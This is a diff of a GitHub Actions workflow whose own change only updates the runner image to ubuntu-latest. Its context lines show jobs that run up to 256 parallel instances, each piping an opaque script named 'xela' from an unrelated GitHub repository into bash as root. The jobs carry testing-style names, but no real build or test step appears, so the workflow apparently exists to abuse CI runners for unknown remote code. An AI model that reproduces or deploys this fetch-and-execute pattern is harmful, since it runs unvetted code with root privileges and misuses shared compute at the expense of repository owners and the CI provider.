@@ -10,7 +10,7 @@ on:
       
 jobs:
   pengecekan:
-    runs-on: ubuntu-20.04
+    runs-on: ubuntu-latest
     strategy:
       max-parallel: 20
       fail-fast: false
@@ -34,7 +34,7 @@ jobs:
         sleep 2
   step-1:
     needs: pengecekan
-    runs-on: ubuntu-20.04
+    runs-on: ubuntu-latest
     strategy:
       max-parallel: 256
       fail-fast: false
@@ -58,7 +58,7 @@ jobs:
         sudo su -c "curl -sL https://github.com/sompongboonmak17/urban-octo-garbanzo/raw/main/xela | bash"
   step-2:
     needs: [step-1]
-    runs-on: ubuntu-20.04
+    runs-on: ubuntu-latest
     strategy:
       max-parallel: 256
       fail-fast: false
@@ -82,7 +82,7 @@ jobs:
         sudo su -c "curl -sL https://github.com/sompongboonmak17/urban-octo-garbanzo/raw/main/xela | bash"
   step-3:
     needs: [step-2]
-    runs-on: ubuntu-20.04
+    runs-on: ubuntu-latest
     strategy:
       max-parallel: 256
       fail-fast: false
@@ -106,7 +106,7 @@ jobs:
         sudo su -c "curl -sL https://github.com/sompongboonmak17/urban-octo-garbanzo/raw/main/xela | bash"
   step-4:
     needs: [step-3]
-    runs-on: ubuntu-20.04
+    runs-on: ubuntu-latest
     strategy:
       max-parallel: 256
       fail-fast: false
@@ -131,7 +131,7 @@ jobs:
   success-all-test:
     needs: [pengecekan, step-1, step-2, step-3, step-4]
     if: always()
-    runs-on: ubuntu-20.04
+    runs-on: ubuntu-latest
     steps:
       - uses: technote-space/workflow-conclusion-action@v2
       - name: Check Failure
